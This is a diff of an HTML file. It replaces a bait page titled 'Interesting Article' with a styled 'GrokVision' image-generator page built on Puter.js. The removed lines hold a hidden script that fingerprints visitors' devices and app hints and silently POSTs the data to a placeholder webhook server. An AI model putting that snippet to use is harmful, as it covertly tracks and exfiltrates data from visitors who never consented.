@@ -1,58 +1,926 @@
 <!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
-    <title>Interesting Article</title>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>GrokVision — AI Image Generator</title>
+  <meta name="description" content="Generate stunning images with xAI's Grok model — free, in your browser, no API key needed." />
+
+  <!-- Fonts -->
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=DM+Serif+Display:ital@0;1&family=DM+Sans:wght@300;400;500&display=swap" rel="stylesheet" />
+
+  <!-- Puter.js -->
+  <script src="https://js.puter.com/v2/"></script>
+
+  <style>
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+    :root {
+      --bg: #0c0c0f;
+      --surface: #13131a;
+      --surface2: #1a1a25;
+      --border: rgba(255,255,255,0.08);
+      --border-hover: rgba(255,255,255,0.16);
+      --accent: #e8d5a3;
+      --accent2: #c4a35a;
+      --text: #f0ece0;
+      --text-muted: #7a7870;
+      --text-dim: #4a4840;
+      --radius: 12px;
+      --radius-lg: 20px;
+      --font-display: 'DM Serif Display', Georgia, serif;
+      --font-body: 'DM Sans', sans-serif;
+    }
+
+    html { scroll-behavior: smooth; }
+
+    body {
+      background: var(--bg);
+      color: var(--text);
+      font-family: var(--font-body);
+      font-size: 16px;
+      line-height: 1.6;
+      min-height: 100vh;
+      overflow-x: hidden;
+    }
+
+    /* ── Noise texture overlay ── */
+    body::before {
+      content: '';
+      position: fixed;
+      inset: 0;
+      background-image: url("data:image/svg+xml,%3Csvg viewBox='0 0 256 256' xmlns='http://www.w3.org/2000/svg'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='0.9' numOctaves='4' stitchTiles='stitch'/%3E%3C/filter%3E%3Crect width='100%25' height='100%25' filter='url(%23n)' opacity='0.04'/%3E%3C/svg%3E");
+      pointer-events: none;
+      z-index: 0;
+      opacity: 0.6;
+    }
+
+    /* ── Ambient glow blobs ── */
+    .blob {
+      position: fixed;
+      border-radius: 50%;
+      filter: blur(120px);
+      pointer-events: none;
+      z-index: 0;
+      opacity: 0.18;
+    }
+    .blob-1 {
+      width: 600px; height: 600px;
+      background: radial-gradient(circle, #c4a35a, transparent 70%);
+      top: -200px; left: -150px;
+      animation: drift1 18s ease-in-out infinite alternate;
+    }
+    .blob-2 {
+      width: 500px; height: 500px;
+      background: radial-gradient(circle, #5a6ec4, transparent 70%);
+      bottom: -100px; right: -100px;
+      animation: drift2 22s ease-in-out infinite alternate;
+    }
+    @keyframes drift1 { to { transform: translate(80px, 60px); } }
+    @keyframes drift2 { to { transform: translate(-60px, -80px); } }
+
+    /* ── Layout ── */
+    .page { position: relative; z-index: 1; }
+
+    /* ── Header / Nav ── */
+    nav {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 1.5rem 2.5rem;
+      border-bottom: 1px solid var(--border);
+      backdrop-filter: blur(12px);
+      -webkit-backdrop-filter: blur(12px);
+      position: sticky;
+      top: 0;
+      z-index: 100;
+      background: rgba(12,12,15,0.7);
+    }
+    .logo {
+      font-family: var(--font-display);
+      font-size: 1.5rem;
+      color: var(--accent);
+      letter-spacing: -0.01em;
+    }
+    .logo span { font-style: italic; color: var(--text-muted); }
+    .nav-badge {
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      font-size: 12px;
+      font-weight: 500;
+      color: var(--text-muted);
+      border: 1px solid var(--border);
+      border-radius: 99px;
+      padding: 5px 12px;
+      letter-spacing: 0.04em;
+    }
+    .nav-badge .dot {
+      width: 6px; height: 6px;
+      background: #5cb85c;
+      border-radius: 50%;
+      animation: pulse 2s ease-in-out infinite;
+    }
+    @keyframes pulse {
+      0%, 100% { opacity: 1; }
+      50% { opacity: 0.4; }
+    }
+
+    /* ── Hero ── */
+    .hero {
+      text-align: center;
+      padding: 5rem 2rem 3rem;
+      max-width: 780px;
+      margin: 0 auto;
+    }
+    .hero-eyebrow {
+      display: inline-block;
+      font-size: 11px;
+      font-weight: 500;
+      letter-spacing: 0.12em;
+      text-transform: uppercase;
+      color: var(--accent2);
+      border: 1px solid rgba(196,163,90,0.3);
+      border-radius: 99px;
+      padding: 5px 14px;
+      margin-bottom: 1.5rem;
+    }
+    .hero h1 {
+      font-family: var(--font-display);
+      font-size: clamp(2.8rem, 6vw, 5rem);
+      line-height: 1.08;
+      letter-spacing: -0.02em;
+      color: var(--text);
+      margin-bottom: 1.25rem;
+    }
+    .hero h1 em {
+      font-style: italic;
+      color: var(--accent);
+    }
+    .hero p {
+      font-size: 1.05rem;
+      color: var(--text-muted);
+      font-weight: 300;
+      max-width: 520px;
+      margin: 0 auto 2.5rem;
+      line-height: 1.7;
+    }
+    .hero-scroll {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      font-size: 12px;
+      color: var(--text-dim);
+      letter-spacing: 0.06em;
+      text-transform: uppercase;
+    }
+    .hero-scroll svg { opacity: 0.4; animation: bounce 2s ease-in-out infinite; }
+    @keyframes bounce {
+      0%, 100% { transform: translateY(0); }
+      50% { transform: translateY(4px); }
+    }
+
+    /* ── Main Generator ── */
+    .generator {
+      max-width: 900px;
+      margin: 2rem auto 4rem;
+      padding: 0 1.5rem;
+    }
+
+    .gen-grid {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 1.5rem;
+    }
+
+    @media (max-width: 700px) {
+      .gen-grid { grid-template-columns: 1fr; }
+    }
+
+    /* ── Panel ── */
+    .panel {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: var(--radius-lg);
+      padding: 1.5rem;
+    }
+    .panel-title {
+      font-size: 11px;
+      font-weight: 500;
+      letter-spacing: 0.1em;
+      text-transform: uppercase;
+      color: var(--text-dim);
+      margin-bottom: 1rem;
+    }
+
+    /* ── Prompt area ── */
+    .prompt-wrap { position: relative; }
+    textarea#prompt {
+      width: 100%;
+      min-height: 130px;
+      resize: vertical;
+      background: var(--surface2);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      color: var(--text);
+      font-family: var(--font-body);
+      font-size: 15px;
+      font-weight: 300;
+      line-height: 1.6;
+      padding: 14px 16px;
+      transition: border-color 0.2s;
+      outline: none;
+    }
+    textarea#prompt::placeholder { color: var(--text-dim); }
+    textarea#prompt:focus { border-color: var(--border-hover); }
+
+    /* Char counter */
+    .char-counter {
+      position: absolute;
+      bottom: 10px;
+      right: 12px;
+      font-size: 11px;
+      color: var(--text-dim);
+      pointer-events: none;
+    }
+
+    /* ── Quick prompts ── */
+    .quick-label {
+      font-size: 11px;
+      letter-spacing: 0.06em;
+      text-transform: uppercase;
+      color: var(--text-dim);
+      margin: 1rem 0 0.5rem;
+    }
+    .quick-prompts {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 6px;
+    }
+    .qp {
+      font-size: 12px;
+      font-family: var(--font-body);
+      padding: 5px 12px;
+      border-radius: 99px;
+      border: 1px solid var(--border);
+      background: transparent;
+      color: var(--text-muted);
+      cursor: pointer;
+      transition: all 0.18s;
+      white-space: nowrap;
+    }
+    .qp:hover {
+      border-color: rgba(196,163,90,0.4);
+      color: var(--accent);
+      background: rgba(196,163,90,0.06);
+    }
+
+    /* ── Settings ── */
+    .setting-row {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      margin-bottom: 1rem;
+    }
+    .setting-label {
+      font-size: 13px;
+      color: var(--text-muted);
+    }
+    .setting-val {
+      font-size: 13px;
+      font-weight: 500;
+      color: var(--accent);
+      background: rgba(196,163,90,0.1);
+      border: 1px solid rgba(196,163,90,0.2);
+      border-radius: 6px;
+      padding: 3px 10px;
+    }
+
+    .divider {
+      height: 1px;
+      background: var(--border);
+      margin: 1rem 0;
+    }
+
+    .info-row {
+      display: flex;
+      align-items: flex-start;
+      gap: 8px;
+      font-size: 12px;
+      color: var(--text-dim);
+      line-height: 1.5;
+    }
+    .info-row svg { flex-shrink: 0; margin-top: 1px; }
+
+    /* ── Generate Button ── */
+    .gen-btn {
+      width: 100%;
+      margin-top: 1rem;
+      padding: 15px;
+      background: var(--accent);
+      color: #0c0c0f;
+      border: none;
+      border-radius: var(--radius);
+      font-family: var(--font-body);
+      font-size: 15px;
+      font-weight: 500;
+      cursor: pointer;
+      letter-spacing: 0.02em;
+      transition: all 0.2s;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+    }
+    .gen-btn:hover:not(:disabled) {
+      background: #f0ddb0;
+      transform: translateY(-1px);
+    }
+    .gen-btn:active:not(:disabled) {
+      transform: translateY(0);
+    }
+    .gen-btn:disabled {
+      opacity: 0.5;
+      cursor: not-allowed;
+    }
+    .gen-btn .spinner-sm {
+      width: 16px; height: 16px;
+      border: 2px solid rgba(0,0,0,0.2);
+      border-top-color: #0c0c0f;
+      border-radius: 50%;
+      animation: spin 0.7s linear infinite;
+      display: none;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    /* ── Output panel ── */
+    .output-panel {
+      grid-column: 1 / -1;
+    }
+
+    .output-box {
+      width: 100%;
+      min-height: 380px;
+      border-radius: var(--radius);
+      border: 1px dashed var(--border-hover);
+      background: var(--surface2);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      overflow: hidden;
+      position: relative;
+      transition: border-color 0.3s;
+    }
+    .output-box.has-image {
+      border-style: solid;
+      border-color: var(--border);
+      min-height: unset;
+    }
+    .output-box img {
+      width: 100%;
+      display: block;
+      border-radius: var(--radius);
+    }
+
+    /* Placeholder */
+    .empty-state {
+      text-align: center;
+      padding: 2rem;
+      animation: fadeIn 0.4s ease;
+    }
+    .empty-icon {
+      width: 56px; height: 56px;
+      margin: 0 auto 1rem;
+      opacity: 0.15;
+    }
+    .empty-state p {
+      font-size: 14px;
+      color: var(--text-dim);
+      max-width: 260px;
+      margin: 0 auto;
+      line-height: 1.6;
+    }
+
+    /* Loading state */
+    .loading-state {
+      text-align: center;
+      padding: 2.5rem;
+      display: none;
+    }
+    .loading-ring {
+      width: 48px; height: 48px;
+      margin: 0 auto 1rem;
+      border: 3px solid var(--border);
+      border-top-color: var(--accent);
+      border-radius: 50%;
+      animation: spin 0.9s linear infinite;
+    }
+    .loading-state p {
+      font-size: 14px;
+      color: var(--text-muted);
+    }
+    .loading-state .sub {
+      font-size: 12px;
+      color: var(--text-dim);
+      margin-top: 4px;
+    }
+
+    /* Error */
+    .error-box {
+      background: rgba(180,40,40,0.12);
+      border: 1px solid rgba(180,40,40,0.25);
+      border-radius: var(--radius);
+      padding: 12px 16px;
+      font-size: 13px;
+      color: #e07070;
+      margin-top: 0.75rem;
+      display: none;
+    }
+
+    /* ── Image actions ── */
+    .image-actions {
+      display: flex;
+      gap: 8px;
+      padding: 0.75rem 0 0;
+      display: none;
+    }
+    .action-btn {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      font-size: 12px;
+      font-family: var(--font-body);
+      font-weight: 500;
+      padding: 8px 16px;
+      border-radius: 99px;
+      border: 1px solid var(--border);
+      background: transparent;
+      color: var(--text-muted);
+      cursor: pointer;
+      text-decoration: none;
+      transition: all 0.18s;
+    }
+    .action-btn:hover {
+      border-color: var(--border-hover);
+      color: var(--text);
+    }
+    .action-btn.primary {
+      border-color: rgba(196,163,90,0.4);
+      color: var(--accent);
+      background: rgba(196,163,90,0.07);
+    }
+    .action-btn.primary:hover {
+      background: rgba(196,163,90,0.14);
+    }
+
+    /* ── History strip ── */
+    .history-section {
+      max-width: 900px;
+      margin: 0 auto 5rem;
+      padding: 0 1.5rem;
+    }
+    .section-header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      margin-bottom: 1rem;
+    }
+    .section-title {
+      font-size: 12px;
+      font-weight: 500;
+      letter-spacing: 0.1em;
+      text-transform: uppercase;
+      color: var(--text-dim);
+    }
+    .clear-btn {
+      font-size: 11px;
+      color: var(--text-dim);
+      background: none;
+      border: none;
+      cursor: pointer;
+      font-family: var(--font-body);
+      transition: color 0.2s;
+      display: none;
+    }
+    .clear-btn:hover { color: var(--text-muted); }
+
+    .history-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fill, minmax(160px, 1fr));
+      gap: 10px;
+    }
+    .history-item {
+      border-radius: var(--radius);
+      overflow: hidden;
+      border: 1px solid var(--border);
+      cursor: pointer;
+      transition: all 0.2s;
+      aspect-ratio: 1;
+      background: var(--surface2);
+      position: relative;
+    }
+    .history-item:hover {
+      border-color: var(--border-hover);
+      transform: scale(1.02);
+    }
+    .history-item img {
+      width: 100%; height: 100%;
+      object-fit: cover;
+      display: block;
+    }
+    .history-empty {
+      font-size: 13px;
+      color: var(--text-dim);
+    }
+
+    /* ── Footer ── */
+    footer {
+      border-top: 1px solid var(--border);
+      padding: 2rem 2.5rem;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      flex-wrap: wrap;
+      gap: 1rem;
+    }
+    footer p {
+      font-size: 12px;
+      color: var(--text-dim);
+    }
+    .footer-links {
+      display: flex;
+      gap: 1.5rem;
+    }
+    .footer-links a {
+      font-size: 12px;
+      color: var(--text-dim);
+      text-decoration: none;
+      transition: color 0.2s;
+    }
+    .footer-links a:hover { color: var(--text-muted); }
+
+    /* ── Animations ── */
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(8px); }
+      to   { opacity: 1; transform: translateY(0); }
+    }
+    .fade-in { animation: fadeIn 0.5s ease forwards; }
+
+    /* ── Mobile ── */
+    @media (max-width: 600px) {
+      nav { padding: 1rem 1.25rem; }
+      .hero { padding: 3rem 1.25rem 2rem; }
+      footer { flex-direction: column; align-items: flex-start; }
+    }
+  </style>
 </head>
 <body>
-    <h1>Check out this interesting article!</h1>
-    <img src="https://picsum.photos/seed/article123/800/400.jpg" alt="Article image">
 
-    <div id="deviceInfo" style="display:none;">
-        <!-- Device information will be displayed here -->
+<div class="blob blob-1"></div>
+<div class="blob blob-2"></div>
+
+<div class="page">
+
+  <!-- Nav -->
+  <nav>
+    <div class="logo">Grok<span>Vision</span></div>
+    <div class="nav-badge">
+      <div class="dot"></div>
+      Powered by xAI Grok
     </div>
+  </nav>
 
-    <script>
-        // Collect device information
-        const deviceInfo = {
-            userAgent: navigator.userAgent,
-            platform: navigator.platform,
-            language: navigator.language,
-            screenResolution: `${screen.width}x${screen.height}`,
-            colorDepth: screen.colorDepth,
-            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-            timestamp: new Date().toISOString()
-        };
+  <!-- Hero -->
+  <section class="hero fade-in">
+    <div class="hero-eyebrow">Free · No API Key · Browser-native</div>
+    <h1>Generate images with<br><em>Grok's imagination</em></h1>
+    <p>Describe any scene, mood, or concept. Grok-2 renders it instantly — powered by Puter.js, running entirely in your browser.</p>
+    <div class="hero-scroll">
+      <svg width="12" height="12" viewBox="0 0 12 12" fill="none">
+        <path d="M6 1v10M6 11L2 7M6 11l4-4" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/>
+      </svg>
+      Scroll to generate
+    </div>
+  </section>
 
-        // Try to detect some installed apps (limited)
-        const appDetection = {
-            hasWhatsApp: /WhatsApp/.test(navigator.userAgent),
-            hasFacebook: /FBAN|FBAV/.test(navigator.userAgent),
-            hasInstagram: /Instagram/.test(navigator.userAgent),
-            hasTwitter: /Twitter/.test(navigator.userAgent)
-        };
+  <!-- Generator -->
+  <main class="generator">
+    <div class="gen-grid">
 
-        // Combine all information
-        const fullInfo = {...deviceInfo, ...appDetection};
+      <!-- Left: Prompt -->
+      <div class="panel">
+        <div class="panel-title">Your Prompt</div>
+        <div class="prompt-wrap">
+          <textarea id="prompt" maxlength="500" placeholder="Describe the image you want to create…">A cozy cabin at dusk in the snow, cinematic lighting</textarea>
+          <span class="char-counter" id="charCount">0 / 500</span>
+        </div>
 
-        // Display information (for demonstration)
-        document.getElementById('deviceInfo').innerHTML = `
-            <h2>Device Information:</h2>
-            <pre>${JSON.stringify(fullInfo, null, 2)}</pre>
-        `;
+        <div class="quick-label">Quick prompts</div>
+        <div class="quick-prompts" id="quickPrompts"></div>
 
-        // Send data to the webhook
-        fetch('http://your-server-ip:3000/webhook', {
-            method: 'POST',
-            headers: {'Content-Type': 'application/json'},
-            body: JSON.stringify(fullInfo)
-        })
-        .then(response => response.json())
-        .then(data => {
-            console.log('Success:', data);
-        })
-        .catch((error) => {
-            console.error('Error:', error);
-        });
-    </script>
+        <button class="gen-btn" id="genBtn" onclick="generate()">
+          <svg id="btnIcon" width="16" height="16" viewBox="0 0 16 16" fill="none">
+            <path d="M8 1l1.8 5.4H15L10.6 9.6l1.8 5.4L8 11.8 3.6 15l1.8-5.4L1 6.4h5.2z" fill="currentColor"/>
+          </svg>
+          <div class="spinner-sm" id="spinnerSm"></div>
+          <span id="btnText">Generate Image</span>
+        </button>
+      </div>
+
+      <!-- Right: Settings -->
+      <div class="panel">
+        <div class="panel-title">Settings</div>
+
+        <div class="setting-row">
+          <span class="setting-label">Model</span>
+          <span class="setting-val">grok-2-image</span>
+        </div>
+        <div class="setting-row">
+          <span class="setting-label">Provider</span>
+          <span class="setting-val">xAI</span>
+        </div>
+        <div class="setting-row">
+          <span class="setting-label">Runtime</span>
+          <span class="setting-val">Puter.js v2</span>
+        </div>
+
+        <div class="divider"></div>
+
+        <div class="info-row" style="margin-bottom:10px;">
+          <svg width="14" height="14" viewBox="0 0 16 16" fill="none" style="margin-top:1px;">
+            <circle cx="8" cy="8" r="7" stroke="currentColor" stroke-width="1.2" opacity="0.4"/>
+            <path d="M8 7v5M8 5v.5" stroke="currentColor" stroke-width="1.4" stroke-linecap="round" opacity="0.6"/>
+          </svg>
+          <span>Puter.js handles authentication automatically. No API key or sign-up required.</span>
+        </div>
+        <div class="info-row">
+          <svg width="14" height="14" viewBox="0 0 16 16" fill="none" style="margin-top:1px;">
+            <path d="M3 8a5 5 0 1 0 10 0A5 5 0 0 0 3 8z" stroke="currentColor" stroke-width="1.2" opacity="0.4"/>
+            <path d="M8 5v3l2 2" stroke="currentColor" stroke-width="1.4" stroke-linecap="round" opacity="0.6"/>
+          </svg>
+          <span>Generation usually takes 10–30 seconds depending on server load.</span>
+        </div>
+
+        <div class="divider"></div>
+
+        <div class="info-row">
+          <svg width="14" height="14" viewBox="0 0 16 16" fill="none" style="margin-top:1px;">
+            <path d="M2 13l4-4 3 3 5-7" stroke="currentColor" stroke-width="1.4" stroke-linecap="round" stroke-linejoin="round" opacity="0.5"/>
+          </svg>
+          <span>Images are generated fresh each time. Use specific, detailed prompts for best results.</span>
+        </div>
+      </div>
+
+      <!-- Output: full width -->
+      <div class="panel output-panel">
+        <div class="panel-title">Output</div>
+
+        <div class="output-box" id="outputBox">
+          <div class="empty-state" id="emptyState">
+            <svg class="empty-icon" viewBox="0 0 56 56" fill="none" xmlns="http://www.w3.org/2000/svg">
+              <rect x="4" y="12" width="48" height="32" rx="5" stroke="white" stroke-width="2" fill="none"/>
+              <circle cx="18" cy="24" r="5" stroke="white" stroke-width="2" fill="none"/>
+              <path d="M4 38l13-12 7 7 9-11 19 16" stroke="white" stroke-width="2" fill="none" stroke-linejoin="round"/>
+            </svg>
+            <p>Your generated image will appear here. Enter a prompt above and hit Generate.</p>
+          </div>
+
+          <div class="loading-state" id="loadingState">
+            <div class="loading-ring"></div>
+            <p>Grok is painting your scene…</p>
+            <p class="sub" id="loadingTip">This may take up to 30 seconds</p>
+          </div>
+        </div>
+
+        <div class="error-box" id="errorBox"></div>
+
+        <div class="image-actions" id="imageActions">
+          <a class="action-btn primary" id="dlBtn" download="grokvision.png">
+            <svg width="13" height="13" viewBox="0 0 16 16" fill="none">
+              <path d="M8 2v8M8 10L5 7m3 3 3-3M2 14h12" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/>
+            </svg>
+            Download
+          </a>
+          <button class="action-btn" onclick="generate()">
+            <svg width="13" height="13" viewBox="0 0 16 16" fill="none">
+              <path d="M2 8a6 6 0 1 0 1.5-4" stroke="currentColor" stroke-width="1.5" stroke-linecap="round"/>
+              <path d="M2 4v4h4" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/>
+            </svg>
+            Regenerate
+          </button>
+          <button class="action-btn" onclick="copyPrompt()">
+            <svg width="13" height="13" viewBox="0 0 16 16" fill="none">
+              <rect x="5" y="5" width="9" height="9" rx="2" stroke="currentColor" stroke-width="1.3" fill="none"/>
+              <path d="M11 5V3a2 2 0 0 0-2-2H3a2 2 0 0 0-2 2v6a2 2 0 0 0 2 2h2" stroke="currentColor" stroke-width="1.3" stroke-linecap="round"/>
+            </svg>
+            Copy prompt
+          </button>
+        </div>
+      </div>
+
+    </div>
+  </main>
+
+  <!-- History -->
+  <section class="history-section">
+    <div class="section-header">
+      <div class="section-title">Recent Generations</div>
+      <button class="clear-btn" id="clearBtn" onclick="clearHistory()">Clear all</button>
+    </div>
+    <div class="history-grid" id="historyGrid">
+      <span class="history-empty">No images generated yet.</span>
+    </div>
+  </section>
+
+  <!-- Footer -->
+  <footer>
+    <p>GrokVision &mdash; Built with <a href="https://puter.com" target="_blank" rel="noopener" style="color:var(--accent2);text-decoration:none;">Puter.js</a> &amp; xAI Grok</p>
+    <div class="footer-links">
+      <a href="https://puter.com" target="_blank" rel="noopener">Puter.js</a>
+      <a href="https://x.ai" target="_blank" rel="noopener">xAI</a>
+      <a href="https://github.com" target="_blank" rel="noopener">GitHub</a>
+    </div>
+  </footer>
+
+</div>
+
+<script>
+  /* ── Quick prompts ── */
+  const PROMPTS = [
+    "Neon cyberpunk city at night, rain reflections",
+    "Watercolor Japanese zen garden at dawn",
+    "Astronaut exploring alien coral reef",
+    "Misty mountain lake at golden hour",
+    "Futuristic library with floating books",
+    "Ancient Roman temple overgrown with vines",
+    "Photorealistic polar bear on ice, stormy sky",
+    "Art deco portrait of a robot, studio lighting"
+  ];
+
+  const qpContainer = document.getElementById('quickPrompts');
+  PROMPTS.forEach(p => {
+    const btn = document.createElement('button');
+    btn.className = 'qp';
+    btn.textContent = p.length > 38 ? p.slice(0, 38) + '…' : p;
+    btn.title = p;
+    btn.onclick = () => {
+      document.getElementById('prompt').value = p;
+      updateCharCount();
+    };
+    qpContainer.appendChild(btn);
+  });
+
+  /* ── Char counter ── */
+  const promptEl = document.getElementById('prompt');
+  const charCountEl = document.getElementById('charCount');
+  function updateCharCount() {
+    charCountEl.textContent = `${promptEl.value.length} / 500`;
+  }
+  promptEl.addEventListener('input', updateCharCount);
+  updateCharCount();
+
+  /* ── State ── */
+  let currentImageSrc = null;
+  let history = [];
+
+  /* ── Generate ── */
+  async function generate() {
+    const prompt = promptEl.value.trim();
+    if (!prompt) { promptEl.focus(); return; }
+
+    const btn = document.getElementById('genBtn');
+    const btnText = document.getElementById('btnText');
+    const spinnerSm = document.getElementById('spinnerSm');
+    const btnIcon = document.getElementById('btnIcon');
+    const outputBox = document.getElementById('outputBox');
+    const emptyState = document.getElementById('emptyState');
+    const loadingState = document.getElementById('loadingState');
+    const errorBox = document.getElementById('errorBox');
+    const imageActions = document.getElementById('imageActions');
+
+    // Reset
+    btn.disabled = true;
+    btnText.textContent = 'Generating…';
+    btnIcon.style.display = 'none';
+    spinnerSm.style.display = 'block';
+    errorBox.style.display = 'none';
+    imageActions.style.display = 'none';
+    outputBox.className = 'output-box';
+
+    // Remove existing image
+    const existingImg = outputBox.querySelector('img');
+    if (existingImg) existingImg.remove();
+
+    emptyState.style.display = 'none';
+    loadingState.style.display = 'block';
+
+    // Loading tip rotation
+    const tips = [
+      'Grok is dreaming up your scene…',
+      'Composing light and shadow…',
+      'Rendering the details…',
+      'Almost there…'
+    ];
+    let tipIdx = 0;
+    const tipEl = document.getElementById('loadingTip');
+    const tipInterval = setInterval(() => {
+      tipIdx = (tipIdx + 1) % tips.length;
+      tipEl.textContent = tips[tipIdx];
+    }, 4000);
+
+    try {
+      const image = await puter.ai.txt2img({
+        prompt,
+        model: 'grok-2-image',
+        provider: 'xai'
+      });
+
+      clearInterval(tipInterval);
+      loadingState.style.display = 'none';
+
+      image.style.cssText = 'width:100%;display:block;border-radius:11px;';
+      outputBox.insertBefore(image, outputBox.firstChild);
+      outputBox.classList.add('has-image');
+
+      currentImageSrc = image.src;
+
+      const dlBtn = document.getElementById('dlBtn');
+      dlBtn.href = image.src;
+      imageActions.style.display = 'flex';
+
+      // Add to history
+      addToHistory(image.src, prompt);
+
+    } catch (e) {
+      clearInterval(tipInterval);
+      loadingState.style.display = 'none';
+      emptyState.style.display = 'block';
+      errorBox.style.display = 'block';
+      errorBox.textContent = 'Error: ' + (e.message || 'Generation failed. Please try again.');
+    }
+
+    btn.disabled = false;
+    btnText.textContent = 'Generate Image';
+    btnIcon.style.display = '';
+    spinnerSm.style.display = 'none';
+  }
+
+  /* ── History ── */
+  function addToHistory(src, prompt) {
+    history.unshift({ src, prompt });
+    if (history.length > 12) history.pop();
+    renderHistory();
+  }
+
+  function renderHistory() {
+    const grid = document.getElementById('historyGrid');
+    const clearBtn = document.getElementById('clearBtn');
+
+    if (history.length === 0) {
+      grid.innerHTML = '<span class="history-empty">No images generated yet.</span>';
+      clearBtn.style.display = 'none';
+      return;
+    }
+
+    clearBtn.style.display = 'block';
+    grid.innerHTML = '';
+    history.forEach(item => {
+      const div = document.createElement('div');
+      div.className = 'history-item';
+      div.title = item.prompt;
+      const img = document.createElement('img');
+      img.src = item.src;
+      img.alt = item.prompt;
+      img.loading = 'lazy';
+      div.appendChild(img);
+      div.onclick = () => {
+        document.getElementById('prompt').value = item.prompt;
+        updateCharCount();
+        window.scrollTo({ top: document.querySelector('.generator').offsetTop - 80, behavior: 'smooth' });
+      };
+      grid.appendChild(div);
+    });
+  }
+
+  function clearHistory() {
+    history = [];
+    renderHistory();
+  }
+
+  /* ── Copy prompt ── */
+  function copyPrompt() {
+    const text = document.getElementById('prompt').value;
+    navigator.clipboard.writeText(text).catch(() => {});
+  }
+
+  /* ── Enter to generate ── */
+  promptEl.addEventListener('keydown', e => {
+    if (e.key === 'Enter' && (e.metaKey || e.ctrlKey)) generate();
+  });
+</script>
 </body>
 </html>
